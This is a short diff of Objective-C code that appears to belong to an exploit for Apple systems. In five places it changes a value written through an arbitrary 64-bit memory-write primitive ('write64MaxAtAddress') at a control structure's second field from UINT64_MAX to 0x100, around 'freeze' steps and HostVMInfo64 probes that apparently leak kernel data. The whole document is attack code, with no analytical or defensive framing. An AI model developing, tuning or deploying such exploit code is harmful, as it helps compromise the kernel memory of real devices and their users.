@@ -1698,7 +1698,7 @@ static void KSLideLogToContext(void *opaque, const char *message) {
         mach_msg_type_number_t probeCount = 0;
         BOOL frozen = addressOK &&
             [self write64MaxAtAddress:control value:UINT64_MAX error:error] &&
-            [self write64MaxAtAddress:control + 8 value:UINT64_MAX error:error];
+            [self write64MaxAtAddress:control + 8 value:0x100 error:error];
         NSData *frozenA = frozen ?
             HostVMInfo64Copy(1, &probeReturn, &probeCount) : nil;
         usleep(1600 * 1000);
@@ -1766,7 +1766,7 @@ static void KSLideLogToContext(void *opaque, const char *message) {
         uint64_t refreshed = ~0ULL;
         BOOL frozen = addressOK &&
             [self write64MaxAtAddress:control value:UINT64_MAX error:error] &&
-            [self write64MaxAtAddress:control + 8 value:UINT64_MAX error:error];
+            [self write64MaxAtAddress:control + 8 value:0x100 error:error];
         NSData *baseline = frozen ?
             HostVMInfo64Copy(1, &probeReturn, &probeCount) : nil;
         NSData *confirm = frozen ?
@@ -3519,7 +3519,7 @@ static void KSLideLogToContext(void *opaque, const char *message) {
                                               value:UINT64_MAX
                                               error:&freezeError];
         BOOL freezeCurrent = freezeLast &&
-            [self write64MaxAtAddress:control + 8 value:UINT64_MAX
+            [self write64MaxAtAddress:control + 8 value:0x100
                                 error:&freezeError];
         if (!freezeCurrent) {
             NSError *ignored = nil;
@@ -3785,7 +3785,7 @@ static void KSLideLogToContext(void *opaque, const char *message) {
                                                           value:UINT64_MAX
                                                           error:&refreshFreezeError];
             BOOL refreshFreezeCurrent = refreshFreezeLast &&
-                [self write64MaxAtAddress:control + 8 value:UINT64_MAX
+                [self write64MaxAtAddress:control + 8 value:0x100
                                     error:&refreshFreezeError];
             NSData *relayRearmedCheck = refreshFreezeCurrent ?
                 HostVMInfo64Copy(1, &hostReturn, &hostCount) : nil;
@@ -4177,7 +4177,7 @@ static void KSLideLogToContext(void *opaque, const char *message) {
                                           value:UINT64_MAX
                                           error:&freezeError];
     BOOL freezeCurrent = freezeLast &&
-        [self write64MaxAtAddress:control + 8 value:UINT64_MAX
+        [self write64MaxAtAddress:control + 8 value:0x100
                             error:&freezeError];
     if (!freezeCurrent) {
         NSError *cleanupError = nil;
